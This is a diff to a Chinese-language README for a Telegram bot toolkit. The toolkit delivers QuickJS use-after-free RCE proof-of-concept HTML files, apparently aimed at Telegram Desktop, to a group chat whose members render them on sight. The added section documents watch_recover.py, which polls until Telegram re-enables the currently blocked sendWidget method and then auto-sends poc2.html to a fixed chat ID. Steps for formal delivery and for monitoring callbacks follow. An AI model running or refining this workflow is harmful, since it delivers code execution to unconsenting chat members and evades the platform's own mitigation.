@@ -7,6 +7,8 @@
 > 因此本文档的 sendWidget 投递链**当前无法落地**，命令保留作恢复后原样重放。
 > 阻断点在 `sendWidget` 方法入口，与「bot 是否在群里」「用户是否关注」「群/私聊」无关。
 > 实测记录见 **`FINDINGS.md`**（7 次 sendWidget 全 400 + 官方口径时间线 + 对照组 sendMessage 成功）。
+> **等恢复**：`python3 watch_recover.py once --chat-id -5441824093`（退出码 10 = 仍禁用 / 0 = 已恢复）；
+> `python3 watch_recover.py wait --chat-id -5441824093 --file poc2.html --interval 300`（轮询，恢复即自动发 poc2.html）。
 
 基于 `https://github.com/bikini/telejam` 的 QuickJS RCE PoC（Telegram Desktop 7.4.2 等受影响版本），
 配套一个 **Telegram Bot HTML widget 投递脚本** —— 用 bot token 调 Bot API，拿 tgid（chat_id），
@@ -24,6 +26,7 @@ bot 往**群 chat_id** 发 widget，群里的人看到即渲染，**无需关注
 | `poc.html` | RCE PoC #1（await using UAF），raw 10035B / zlib9 2868B，sha256 `6b385fbf...4fdf90` |
 | `poc2.html` | RCE PoC #2（generator-prologue UAF），raw 4077B / zlib9 1513B，sha256 `3e2cbc65...d3347` |
 | `README.md` | 原仓库说明（三处 QuickJS 漏洞的根因与影响） |
+| `watch_recover.py` | 恢复监控：`once` 探一次 / `wait` 轮询到恢复自动重放 / `status` 看 state |
 
 ## 前置条件（一次性）
 
@@ -123,3 +126,34 @@ sendWidget(chat_id=-100xxxxxxxxx, html=poc2.html)
 - 投递结果（是否 ok / message_id / error）用 `--dry-run` 或把输出重定向保存：
   `python3 tg_widget.py send ... | tee logs/send-$(date +%s).log`
 - 测试完删消息、轮换暴露过的 bot token（原仓库 README 要求）。
+
+
+## 恢复监控与自动重放（watch_recover.py）
+
+服务端当前禁用 sendWidget。本脚本轮询探测，一旦官方恢复（sendWidget 返回 ok），
+立刻把 `--file` 指定的 html 自动发到 `--chat-id`，无需改一行代码：
+
+```bash
+cd telejam
+export TG_BOT_TOKEN='<BOT_TOKEN>'
+
+# 只探一次（适合 cron，每 10 分钟一次）
+python3 watch_recover.py once --chat-id -5441824093; echo "exit=$?"
+# 退出码: 0=已恢复并发送成功 / 10=仍被禁用(正常) / 2=token 失效 / 1=其它
+
+# 轮询等待，恢复即自动发送 poc2.html
+python3 watch_recover.py wait --chat-id -5441824093 --file poc2.html --interval 300
+# 想限时：--max-wait 43200（12 小时）；想一直等：不传 --max-wait
+
+# 看上次探测状态
+python3 watch_recover.py status
+```
+
+state 落在 `logs/watch_recover_state.json`，日志 `logs/watch_recover.log`（均被 .gitignore 忽略）。
+
+### 恢复后要做的事（按顺序）
+
+1. `python3 watch_recover.py once --chat-id -5441824093` 确认 exit=0。
+2. `python3 tg_widget.py send --chat-id -5441824093 --file poc2.html --via widget --allow-queries` 正式投递。
+3. `python3 tg_widget.py watch -s 30` 看群里有没有回执消息。
+4. 收尾：删除测试消息、`@BotFather /revoke` 轮换已暴露 token。
